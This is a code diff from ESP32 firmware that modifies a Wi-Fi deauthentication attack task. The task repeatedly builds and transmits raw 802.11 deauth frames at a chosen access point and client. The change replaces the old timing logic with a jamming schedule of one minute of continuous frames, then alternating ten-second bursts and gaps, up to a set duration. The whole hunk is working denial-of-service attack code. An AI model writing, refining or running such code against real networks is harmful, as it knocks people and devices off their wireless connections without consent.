@@ -3751,36 +3751,35 @@ static void deauth_normal_task(void *arg) {
     int idx = (int)(intptr_t)arg;
     if (!s_deauth_targets[idx].active) { vTaskDelete(NULL); return; }
     uint8_t frame[26];
-    int64_t now_ms = esp_timer_get_time() / 1000;
-    int64_t jam_until = now_ms + DEAUTH_JAM_MIN_MS;   /* pehla 1 min continuous */
-    bool in_jam = true;
-    int64_t burst_until = 0;
-    int64_t next_burst = 0;
+    int64_t start_ms = esp_timer_get_time() / 1000;
+    int64_t end_ms = start_ms + (int64_t)s_deauth_targets[idx].duration_s * 1000;
+    int state = 0;  /* 0=continuous jam, 1=gap, 2=burst */
+    int64_t state_until = start_ms + 60000;  /* first 60s continuous jam */
 
     while (s_deauth_attack_on && s_deauth_targets[idx].active) {
-        now_ms = esp_timer_get_time() / 1000;
-        if (in_jam) {
-            if (now_ms >= jam_until) {
-                in_jam = false;
-                burst_until = 0;
-                next_burst = now_ms + 10000;   /* 10s gap */
-            }
-        } else {
-            if (burst_until == 0 && now_ms >= next_burst) {
-                burst_until = now_ms + 10000;  /* 10s jam */
-            }
-            if (burst_until > 0 && now_ms >= burst_until) {
-                burst_until = 0;
-                next_burst = now_ms + 10000;   /* phir 10s gap */
+        int64_t now_ms = esp_timer_get_time() / 1000;
+        if (now_ms >= end_ms) break;
+
+        if (now_ms >= state_until) {
+            if (state == 0) {
+                state = 1;
+                state_until = now_ms + 10000;  /* 10s gap */
+            } else if (state == 1) {
+                state = 2;
+                state_until = now_ms + 10000;  /* 10s burst */
+            } else {
+                state = 1;
+                state_until = now_ms + 10000;  /* 10s gap */
             }
         }
-        if (in_jam || burst_until > 0) {
+
+        if (state == 0 || state == 2) {
             deauth_frame_build(frame, s_deauth_targets[idx].bssid, s_deauth_targets[idx].client);
             esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, 26, true);
             if (e == ESP_OK) { s_deauth_attack_count++; s_deauth_last_err = 0; }
             else { s_deauth_last_err = (int)e; }
         }
-        vTaskDelay(pdMS_TO_TICKS(50));
+        vTaskDelay(pdMS_TO_TICKS(state == 2 ? 100 : 50));
     }
     s_deauth_targets[idx].active = false;
     vTaskDelete(NULL);
